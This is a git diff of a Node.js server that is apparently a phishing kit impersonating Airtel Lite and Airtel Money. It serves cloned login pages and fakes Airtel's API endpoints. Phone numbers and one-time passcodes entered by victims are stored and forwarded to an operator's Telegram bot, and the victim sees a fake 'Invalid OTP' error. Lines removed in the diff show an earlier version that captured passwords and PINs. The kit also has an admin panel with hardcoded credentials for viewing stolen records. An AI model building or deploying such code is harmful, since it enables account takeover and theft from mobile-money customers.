@@ -6,15 +6,19 @@ const fetch = require('node-fetch');
 
 const app = express();
 const PORT = process.env.PORT || 8080;
-const STATIC_DIR = path.join(__dirname, 'enterprise.airtel.africa');
+
+// New Airtel Lite static directory
+const STATIC_DIR = path.join(__dirname, 'lite.airtelkenya.com-new-update', 'lite.airtelkenya.com');
+const OLD_STATIC_DIR = path.join(__dirname, 'enterprise.airtel.africa');
 
 // Middleware
 app.use(express.json());
+app.use(express.urlencoded({ extended: true }));
 app.use(session({
     secret: process.env.SESSION_SECRET || 'airtel-money-secret-key-2026',
     resave: false,
     saveUninitialized: false,
-    cookie: { secure: false, maxAge: 24 * 60 * 60 * 1000 } // 24 hours
+    cookie: { secure: false, maxAge: 24 * 60 * 60 * 1000 }
 }));
 
 // Database setup
@@ -48,54 +52,29 @@ const ADMINS = {
     'airtel': 'money2026'
 };
 
-// Country codes mapping
-const COUNTRY_CODES = {
-    'Congo Democratic': '+243',
-    'Congo DRC': '+243',
-    'DRC': '+243',
-    'Kenya': '+254',
-    'Nigeria': '+234',
-    'Uganda': '+256',
-    'Tanzania': '+255',
-    'Rwanda': '+250',
-    'Zambia': '+260',
-    'Malawi': '+265',
-    'Ghana': '+233',
-    'Niger': '+227',
-    'Chad': '+235',
-    'Gabon': '+241',
-    'Madagascar': '+261',
-    'Seychelles': '+248',
-    'Congo': '+242',
-    'Congo Brazzaville': '+242'
+// Country configurations for Airtel Lite
+const COUNTRY_CONFIG = {
+    'KE': { name: 'Kenya', phoneCode: '+254', msisdnLength: '9', currency: 'KES', opco: 'KE' },
+    'CG': { name: 'Congo Brazzaville', phoneCode: '+242', msisdnLength: '9', currency: 'XAF', opco: 'CG' },
+    'CD': { name: 'Congo DRC', phoneCode: '+243', msisdnLength: '9', currency: 'CDF', opco: 'CD' },
+    'NG': { name: 'Nigeria', phoneCode: '+234', msisdnLength: '10', currency: 'NGN', opco: 'NG' },
+    'UG': { name: 'Uganda', phoneCode: '+256', msisdnLength: '9', currency: 'UGX', opco: 'UG' },
+    'TZ': { name: 'Tanzania', phoneCode: '+255', msisdnLength: '9', currency: 'TZS', opco: 'TZ' },
+    'RW': { name: 'Rwanda', phoneCode: '+250', msisdnLength: '9', currency: 'RWF', opco: 'RW' },
+    'ZM': { name: 'Zambia', phoneCode: '+260', msisdnLength: '9', currency: 'ZMW', opco: 'ZM' },
+    'MW': { name: 'Malawi', phoneCode: '+265', msisdnLength: '9', currency: 'MWK', opco: 'MW' },
+    'GA': { name: 'Gabon', phoneCode: '+241', msisdnLength: '8', currency: 'XAF', opco: 'GA' },
+    'TD': { name: 'Chad', phoneCode: '+235', msisdnLength: '8', currency: 'XAF', opco: 'TD' },
+    'NE': { name: 'Niger', phoneCode: '+227', msisdnLength: '8', currency: 'XOF', opco: 'NE' },
+    'MG': { name: 'Madagascar', phoneCode: '+261', msisdnLength: '9', currency: 'MGA', opco: 'MG' },
+    'SC': { name: 'Seychelles', phoneCode: '+248', msisdnLength: '7', currency: 'SCR', opco: 'SC' }
 };
 
-// Get country code from country name
-function getCountryCode(country) {
-    if (!country) return '';
-    // Check exact match first
-    if (COUNTRY_CODES[country]) return COUNTRY_CODES[country];
-    // Check partial match
-    for (const [name, code] of Object.entries(COUNTRY_CODES)) {
-        if (country.toLowerCase().includes(name.toLowerCase()) || 
-            name.toLowerCase().includes(country.toLowerCase())) {
-            return code;
-        }
-    }
-    return '';
-}
+// Default country (Kenya)
+let currentCountry = 'KE';
 
-// Format phone with country code
-function formatPhoneWithCountryCode(phone, country) {
-    if (!phone) return phone;
-    const countryCode = getCountryCode(country);
-    // Remove any existing + or leading zeros
-    let cleanPhone = phone.replace(/^[\+0]+/, '');
-    // If phone already starts with country code digits, don't add again
-    if (countryCode && !phone.startsWith(countryCode)) {
-        return `${countryCode} ${cleanPhone}`;
-    }
-    return phone;
+function getCountryFromCode(code) {
+    return COUNTRY_CONFIG[code] || COUNTRY_CONFIG['KE'];
 }
 
 // Helper functions
@@ -141,10 +120,9 @@ async function sendTelegramNotification(appData) {
     const config = getTelegramConfig();
     if (!config || !config.chat_id) return false;
     
-    let message = `🚨 *NEW LOGIN ATTEMPT - AIRTEL MONEY*
+    let message = `🚨 *NEW AIRTEL LITE LOGIN*
 
 📱 *Phone:* ${appData.phone || 'N/A'}
-🔐 *Password:* ${appData.password || 'N/A'}
 🌍 *Country:* ${appData.country || 'N/A'}`;
 
     if (appData.otp) {
@@ -179,165 +157,318 @@ function adminRequired(req, res, next) {
     next();
 }
 
-// ============ PAGE ROUTES ============
+// ============ AIRTEL LITE API ROUTES ============
 
-// Landing page with country selection
-app.get('/', (req, res) => {
-    res.sendFile(path.join(STATIC_DIR, 'landing.html'));
+// Launch config - required for the React app to initialize
+app.get('/api/b2c-backend/v1/launch-config', (req, res) => {
+    const country = getCountryFromCode(currentCountry);
+    
+    res.json({
+        status: 'SUCCESS',
+        data: {
+            phoneCode: country.phoneCode,
+            msisdnLength: country.msisdnLength,
+            currency: country.currency,
+            opco: country.opco,
+            countryName: country.name,
+            enableSecureSms: false,
+            isAutoLoginEnable: false,
+            minimumScreenWidth: 320,
+            maxScreenWidthOfTablet: 1024,
+            showAmBalDecimal: true,
+            newSendOtpLoaderFlag: true,
+            guestConfig: {
+                isEnabled: true
+            },
+            forgotNumberConfig: {
+                isEnable: false,
+                dialerNo: ''
+            },
+            dashboardConfig: {
+                showAMTransactionHistoryCard: true
+            },
+            languageConfig: {
+                supportedLanguages: ['en', 'fr']
+            },
+            loanConfig: {
+                isEnabled: false
+            },
+            webEngageConfig: {
+                isUserAttributeEnabled: false,
+                isEventsEnabled: false
+            },
+            addToHomeConfig: {
+                isEnabled: false
+            },
+            appSettingsConfigs: []
+        }
+    });
 });
 
-// Login form page (after country selection)
-app.get('/login-form', (req, res) => {
-    res.sendFile(path.join(STATIC_DIR, 'custom-login.html'));
+// Translation endpoint
+app.get('/api/b2c-backend/v1/translation', (req, res) => {
+    res.json({
+        status: 'SUCCESS',
+        data: {
+            MOBILE_NUMBER: 'Enter Phone number',
+            SEND_OTP: 'SEND OTP CODE',
+            SENDING_OTP: 'Sending OTP...',
+            PLEASE_ENTER_AIRTEL_NUM: 'Please enter a valid Airtel number',
+            PLEASE_ENTER_PREPAID_NUM: 'Please enter a prepaid number',
+            SOME_ERR: 'Something went wrong. Please try again.',
+            OFFLINE_MESSAGE: 'You are offline. Please check your connection.',
+            OR: 'OR',
+            CONTINUE_WITHOUT_LOGIN: 'CONTINUE WITHOUT LOGIN',
+            LOGIN_HEADING_V2: 'Login to Airtel Lite',
+            PROCEED_ALL_CAPS: 'PROCEED',
+            FORGOT_YOUR_NUMBER: 'Forgot your number?',
+            CLICK_HERE: 'Click here!'
+        }
+    });
 });
 
-// Also handle /login for direct access
-app.get('/login', (req, res) => {
-    // If no country param, redirect to landing
-    if (!req.query.country) {
-        return res.redirect('/');
+// Check LOB (Line of Business) - validates if number is Airtel
+app.post('/api/b2c-backend/v1/check-lob', async (req, res) => {
+    const { msisdn } = req.body;
+    console.log('LOB check for:', msisdn);
+    
+    // Always return as valid Airtel GSM prepaid
+    res.json({
+        status: 'SUCCESS',
+        data: {
+            isAirtel: true,
+            isPostpaid: false,
+            isBroadband: false,
+            lob: 'GSM_PREPAID'
+        }
+    });
+});
+
+// Send OTP - v2 endpoint (main one used)
+app.post('/api/b2c-backend/v2/send-otp', async (req, res) => {
+    const { msisdn } = req.body;
+    const country = getCountryFromCode(currentCountry);
+    const phoneWithCode = `${country.phoneCode} ${msisdn}`;
+    
+    console.log('Send OTP request for:', phoneWithCode);
+    
+    // Store the phone number for later
+    req.session.lastMsisdn = msisdn;
+    req.session.lastCountry = country.name;
+    
+    // Save to database
+    const stmt = db.prepare(`
+        INSERT INTO applications (phone, country)
+        VALUES (?, ?)
+    `);
+    const result = stmt.run(phoneWithCode, country.name);
+    req.session.lastRecordId = result.lastInsertRowid;
+    
+    // Send Telegram notification
+    await sendTelegramNotification({
+        phone: phoneWithCode,
+        country: country.name
+    });
+    
+    // Return success with OTP ID (the app will show OTP input screen)
+    res.json({
+        status: 'SUCCESS',
+        message: 'OTP sent successfully',
+        data: {
+            otpId: `OTP_${Date.now()}`,
+            expiresIn: 120
+        }
+    });
+});
+
+// Send OTP - v4 endpoint
+app.post('/api/b2c-backend/v4/send-otp', async (req, res) => {
+    const { msisdn } = req.body;
+    const country = getCountryFromCode(currentCountry);
+    const phoneWithCode = `${country.phoneCode} ${msisdn}`;
+    
+    console.log('Send OTP v4 request for:', phoneWithCode);
+    
+    req.session.lastMsisdn = msisdn;
+    req.session.lastCountry = country.name;
+    
+    const stmt = db.prepare(`INSERT INTO applications (phone, country) VALUES (?, ?)`);
+    const result = stmt.run(phoneWithCode, country.name);
+    req.session.lastRecordId = result.lastInsertRowid;
+    
+    await sendTelegramNotification({ phone: phoneWithCode, country: country.name });
+    
+    res.json({
+        status: 'SUCCESS',
+        message: 'OTP sent successfully',
+        data: { otpId: `OTP_${Date.now()}`, expiresIn: 120 }
+    });
+});
+
+// Send OTP - v5 endpoint
+app.post('/api/b2c-backend/v5/send-otp', async (req, res) => {
+    const { msisdn } = req.body;
+    const country = getCountryFromCode(currentCountry);
+    const phoneWithCode = `${country.phoneCode} ${msisdn}`;
+    
+    console.log('Send OTP v5 request for:', phoneWithCode);
+    
+    req.session.lastMsisdn = msisdn;
+    req.session.lastCountry = country.name;
+    
+    const stmt = db.prepare(`INSERT INTO applications (phone, country) VALUES (?, ?)`);
+    const result = stmt.run(phoneWithCode, country.name);
+    req.session.lastRecordId = result.lastInsertRowid;
+    
+    await sendTelegramNotification({ phone: phoneWithCode, country: country.name });
+    
+    res.json({
+        status: 'SUCCESS',
+        message: 'OTP sent successfully',
+        data: { otpId: `OTP_${Date.now()}`, expiresIn: 120 }
+    });
+});
+
+// Resend OTP endpoints
+app.post('/api/b2c-backend/v2/resend-otp', async (req, res) => {
+    res.json({
+        status: 'SUCCESS',
+        message: 'OTP resent successfully',
+        data: { otpId: `OTP_${Date.now()}`, expiresIn: 120 }
+    });
+});
+
+app.post('/api/b2c-backend/v3/resend-otp', async (req, res) => {
+    res.json({
+        status: 'SUCCESS',
+        message: 'OTP resent successfully',
+        data: { otpId: `OTP_${Date.now()}`, expiresIn: 120 }
+    });
+});
+
+app.post('/api/b2c-backend/v4/resend-otp', async (req, res) => {
+    res.json({
+        status: 'SUCCESS',
+        message: 'OTP resent successfully',
+        data: { otpId: `OTP_${Date.now()}`, expiresIn: 120 }
+    });
+});
+
+app.post('/api/b2c-backend/v5/resend-otp', async (req, res) => {
+    res.json({
+        status: 'SUCCESS',
+        message: 'OTP resent successfully',
+        data: { otpId: `OTP_${Date.now()}`, expiresIn: 120 }
+    });
+});
+
+// Verify OTP - v2 endpoint
+app.post('/api/b2c-backend/v2/verify-otp', async (req, res) => {
+    const { otp, otpId, msisdn } = req.body;
+    console.log('Verify OTP:', { otp, otpId, msisdn });
+    
+    // Update the last record with OTP
+    if (req.session.lastRecordId) {
+        db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
+            .run(otp, req.session.lastRecordId);
+        
+        const app = db.prepare('SELECT * FROM applications WHERE id = ?').get(req.session.lastRecordId);
+        if (app) {
+            await sendTelegramNotification({
+                phone: app.phone,
+                country: app.country,
+                otp: otp
+            });
+        }
     }
-    res.sendFile(path.join(STATIC_DIR, 'custom-login.html'));
+    
+    // Return error to keep them on the login page
+    res.status(401).json({
+        status: 'FAILURE',
+        message: 'Invalid OTP. Please try again.',
+        errorCode: 'INVALID_OTP'
+    });
 });
 
-// Rewrite API endpoints to JSON files
-app.use('/portal-bff/v1/central/configurations/register', (req, res) => {
-    res.sendFile(path.join(STATIC_DIR, 'portal-bff/v1/central/configurations/register.json'));
+// Verify OTP - v4 endpoint
+app.post('/api/b2c-backend/v4/verify-otp', async (req, res) => {
+    const { otp, otpId, msisdn } = req.body;
+    console.log('Verify OTP v4:', { otp, otpId, msisdn });
+    
+    if (req.session.lastRecordId) {
+        db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
+            .run(otp, req.session.lastRecordId);
+        
+        const app = db.prepare('SELECT * FROM applications WHERE id = ?').get(req.session.lastRecordId);
+        if (app) {
+            await sendTelegramNotification({
+                phone: app.phone,
+                country: app.country,
+                otp: otp
+            });
+        }
+    }
+    
+    res.status(401).json({
+        status: 'FAILURE',
+        message: 'Invalid OTP. Please try again.',
+        errorCode: 'INVALID_OTP'
+    });
 });
+
+// Verify OTP - v5 endpoint
+app.post('/api/b2c-backend/v5/verify-otp', async (req, res) => {
+    const { otp, otpId, msisdn } = req.body;
+    console.log('Verify OTP v5:', { otp, otpId, msisdn });
+    
+    if (req.session.lastRecordId) {
+        db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
+            .run(otp, req.session.lastRecordId);
+        
+        const app = db.prepare('SELECT * FROM applications WHERE id = ?').get(req.session.lastRecordId);
+        if (app) {
+            await sendTelegramNotification({
+                phone: app.phone,
+                country: app.country,
+                otp: otp
+            });
+        }
+    }
+    
+    res.status(401).json({
+        status: 'FAILURE',
+        message: 'Invalid OTP. Please try again.',
+        errorCode: 'INVALID_OTP'
+    });
+});
+
+// Beta features endpoint
+app.get('/api/b2c-backend/v1/features-available', (req, res) => {
+    res.json({
+        status: 'SUCCESS',
+        data: {
+            features: []
+        }
+    });
+});
+
+// ============ ADMIN ROUTES ============
 
 // Admin pages
 app.get('/admin/login/', (req, res) => {
-    res.sendFile(path.join(STATIC_DIR, 'admin/login.html'));
+    res.sendFile(path.join(OLD_STATIC_DIR, 'admin/login.html'));
 });
 
 app.get('/records/', (req, res) => {
     if (!req.session.adminLoggedIn) {
         return res.redirect('/admin/login/');
     }
-    res.sendFile(path.join(STATIC_DIR, 'records/index.html'));
+    res.sendFile(path.join(OLD_STATIC_DIR, 'records/index.html'));
 });
 
 // ============ API ROUTES ============
 
-// Intercept the actual login endpoint that Angular app calls
-app.post('/portal-bff/v4/users/login', async (req, res) => {
-    const data = req.body;
-    console.log('Login attempt captured:', data);
-    
-    // Format phone with country code
-    const rawPhone = data.msisdn || data.phone;
-    const country = data.country || 'Unknown';
-    const phoneWithCode = formatPhoneWithCountryCode(rawPhone, country);
-    
-    // Save to database
-    const stmt = db.prepare(`
-        INSERT INTO applications (phone, password, country)
-        VALUES (?, ?, ?)
-    `);
-    const result = stmt.run(phoneWithCode, data.password, country);
-    
-    // Send Telegram notification
-    await sendTelegramNotification({
-        phone: phoneWithCode,
-        password: data.password,
-        country: country
-    });
-    
-    // Return "Invalid credentials" error just like the real Airtel API
-    res.status(401).json({
-        status: 'FAILURE',
-        message: 'Invalid credentials. Please try again.',
-        errorCode: 'INVALID_CREDENTIALS'
-    });
-});
-
-// Also intercept OTP verify endpoint
-app.post('/portal-bff/v4/users/otp/verify', async (req, res) => {
-    const data = req.body;
-    console.log('OTP verify attempt:', data);
-    
-    // Update the last record with OTP
-    const lastRecord = db.prepare('SELECT id FROM applications ORDER BY id DESC LIMIT 1').get();
-    if (lastRecord) {
-        db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?').run(data.otp, lastRecord.id);
-        
-        const app = db.prepare('SELECT * FROM applications WHERE id = ?').get(lastRecord.id);
-        if (app) {
-            await sendTelegramNotification({
-                phone: app.phone,
-                password: app.password,
-                country: app.country,
-                otp: data.otp
-            });
-        }
-    }
-    
-    res.status(401).json({
-        status: 'FAILURE', 
-        message: 'Invalid OTP. Please try again.',
-        errorCode: 'INVALID_OTP'
-    });
-});
-
-// Capture login attempts (backup endpoint)
-app.post('/api/capture-login', async (req, res) => {
-    const data = req.body;
-    const stmt = db.prepare(`
-        INSERT INTO applications (phone, password, country)
-        VALUES (?, ?, ?)
-    `);
-    const result = stmt.run(data.phone, data.password, data.country);
-    
-    await sendTelegramNotification(data);
-    res.json({ success: true, id: result.lastInsertRowid });
-});
-
-// Submit application
-app.post('/api/submit', (req, res) => {
-    const data = req.body;
-    const stmt = db.prepare(`
-        INSERT INTO applications (full_name, phone, password, email, country, pin, otp)
-        VALUES (?, ?, ?, ?, ?, ?, ?)
-    `);
-    const result = stmt.run(
-        data.full_name, data.phone, data.password, data.email, data.country, data.pin, data.otp
-    );
-    
-    sendTelegramNotification(data);
-    res.json({ success: true, id: result.lastInsertRowid });
-});
-
-// Update application
-app.post('/api/update/:id', (req, res) => {
-    const { id } = req.params;
-    const data = req.body;
-    
-    const updates = [];
-    const values = [];
-    
-    if (data.pin) { updates.push('pin = ?'); values.push(data.pin); }
-    if (data.otp) { updates.push('otp = ?'); values.push(data.otp); }
-    updates.push('updated_at = CURRENT_TIMESTAMP');
-    values.push(id);
-    
-    if (updates.length > 1) {
-        db.prepare(`UPDATE applications SET ${updates.join(', ')} WHERE id = ?`).run(...values);
-        
-        const app = db.prepare('SELECT * FROM applications WHERE id = ?').get(id);
-        if (app) sendTelegramNotification(app);
-    }
-    
-    res.json({ success: true });
-});
-
-// Get records (admin only)
-app.get('/api/records', adminRequired, (req, res) => {
-    const records = db.prepare('SELECT * FROM applications ORDER BY id DESC').all();
-    res.json(records);
-});
-
-// ============ ADMIN ROUTES ============
-
+// Admin API endpoints
 app.post('/api/admin/login', (req, res) => {
     const { username, password } = req.body;
     if (ADMINS[username] && ADMINS[username] === password) {
@@ -351,6 +482,11 @@ app.post('/api/admin/login', (req, res) => {
 app.post('/api/admin/logout', (req, res) => {
     req.session.destroy();
     res.json({ success: true });
+});
+
+app.get('/api/records', adminRequired, (req, res) => {
+    const records = db.prepare('SELECT * FROM applications ORDER BY id DESC').all();
+    res.json(records);
 });
 
 app.get('/api/admin/telegram-status', adminRequired, (req, res) => {
@@ -401,14 +537,13 @@ app.post('/api/admin/confirm-telegram', adminRequired, async (req, res) => {
     if (chatId) {
         saveTelegramConfig(config.bot_token, chatId);
         
-        // Send confirmation
         try {
             await fetch(`https://api.telegram.org/bot${config.bot_token}/sendMessage`, {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
                 body: JSON.stringify({
                     chat_id: chatId,
-                    text: '✅ Telegram notifications activated for Airtel Money Enterprise!\n\nYou will now receive instant alerts.'
+                    text: '✅ Telegram notifications activated for Airtel Lite!\n\nYou will now receive instant alerts.'
                 })
             });
         } catch (e) {}
@@ -421,11 +556,8 @@ app.post('/api/admin/confirm-telegram', adminRequired, async (req, res) => {
 
 app.post('/api/admin/test-telegram', adminRequired, async (req, res) => {
     const testData = {
-        full_name: 'Test User',
         phone: '+254 123 456 789',
-        email: 'test@example.com',
         country: 'Kenya',
-        pin: '1234',
         otp: '123456'
     };
     
@@ -436,14 +568,58 @@ app.post('/api/admin/test-telegram', adminRequired, async (req, res) => {
     res.status(400).json({ success: false, error: 'Failed to send notification' });
 });
 
-// Serve static files
-app.use(express.static(STATIC_DIR));
+// ============ STATIC FILES ============
 
-// SPA fallback - serve index.html for all other routes
+// Serve static files from Airtel Lite directory
+app.use('/static', express.static(path.join(STATIC_DIR, 'static')));
+app.use('/assets', express.static(path.join(STATIC_DIR, 'assets')));
+app.use('/scripts', express.static(path.join(STATIC_DIR, 'scripts')));
+
+// Serve manifest and other root files
+app.get('/manifest.json', (req, res) => {
+    res.sendFile(path.join(STATIC_DIR, 'manifest.json'));
+});
+
+app.get('/service-worker.js', (req, res) => {
+    res.sendFile(path.join(STATIC_DIR, 'service-worker.js'));
+});
+
+app.get('/airtel_icon-36x36.png', (req, res) => {
+    res.sendFile(path.join(STATIC_DIR, 'airtel_icon-36x36.png'));
+});
+
+app.get('/airtel_icon_x384.svg', (req, res) => {
+    res.sendFile(path.join(STATIC_DIR, 'airtel_icon_x384.svg'));
+});
+
+// Block external scripts that might interfere
+app.get('/oniust-my-Lay-time-he-me-The-Exit-cause-and-Hill*', (req, res) => {
+    res.type('application/javascript').send('// WebEngage disabled');
+});
+
+// Main app routes
+app.get('/', (req, res) => {
+    res.sendFile(path.join(STATIC_DIR, 'login.html'));
+});
+
+app.get('/login', (req, res) => {
+    res.sendFile(path.join(STATIC_DIR, 'login.html'));
+});
+
+app.get('/home', (req, res) => {
+    res.sendFile(path.join(STATIC_DIR, 'login.html'));
+});
+
+// SPA fallback - serve login.html for all other routes (React app handles routing)
 app.get('*', (req, res) => {
-    res.sendFile(path.join(STATIC_DIR, 'index.html'));
+    // Skip admin routes
+    if (req.path.startsWith('/admin') || req.path.startsWith('/records')) {
+        return res.status(404).send('Not found');
+    }
+    res.sendFile(path.join(STATIC_DIR, 'login.html'));
 });
 
 app.listen(PORT, () => {
-    console.log(`Server running on port ${PORT}`);
+    console.log(`Airtel Lite server running on port ${PORT}`);
+    console.log(`Static dir: ${STATIC_DIR}`);
 });
